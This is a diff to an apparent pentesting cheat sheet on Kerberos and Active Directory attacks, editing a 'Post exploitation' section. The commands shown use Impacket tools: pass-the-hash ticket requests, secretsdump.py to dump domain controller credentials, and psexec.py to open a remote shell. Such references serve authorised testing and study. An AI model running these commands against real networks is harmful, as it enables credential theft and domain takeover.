@@ -133,8 +133,10 @@ python3 getTGT.py -hashes lm:nt domain/username
 - Post exploitation
 
 ```
-KRB5CCNAME=user.ccache klist
+export KRB5CCNAME=user.ccache
+klist
 python3 secretsdump.py -k -no-pass -dc.fqdn
+python3 psexec.py -dc-ip <ip> -target-ip <ip> -no-pass -k
 ```
 
 ## GetUserSPN (kerberoast)
